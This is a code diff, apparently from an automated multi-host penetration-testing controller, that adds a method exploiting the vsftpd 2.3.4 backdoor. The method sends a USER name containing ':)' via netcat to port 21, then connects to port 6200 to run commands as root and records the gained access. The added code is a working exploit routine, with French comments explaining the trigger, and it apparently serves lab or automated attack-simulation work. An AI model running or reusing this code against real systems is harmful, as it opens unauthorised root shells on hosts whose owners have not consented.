@@ -246,9 +246,27 @@ class RealMultiHostController:
             return True
         return False
 
+    def exploit_vsftpd(self, host_idx):
+        """Backdoor vsftpd 2.3.4 : un USER avec smiley ':)' ouvre un shell
+        root sur le port 6200. Declenchement direct (fiable), sans payload msf
+        (cmd/unix/interact n'existe plus dans cette version de msf)."""
+        ip = HOSTS[host_idx]
+        subprocess.run(r"printf 'USER x:)\r\nPASS x\r\n' | nc -w 3 " + ip + " 21",
+                       shell=True, capture_output=True, text=True, timeout=10)
+        time.sleep(2)
+        r = subprocess.run("echo id | nc -w 5 " + ip + " 6200",
+                           shell=True, capture_output=True, text=True, timeout=12)
+        if "uid=0" in r.stdout:
+            self.state[host_idx].access = ACCESS_ROOT
+            self.state[host_idx].session_id = f"vsftpd-{host_idx}"
+            return True
+        return False
+
     def exploit(self, host_idx, op_name):
         if op_name == "bindshell":
             return self.bindshell(host_idx)
+        if op_name == "vsftpd":
+            return self.exploit_vsftpd(host_idx)
         module = EXPLOIT_MODULE.get(op_name)
         if module is None:
             return False
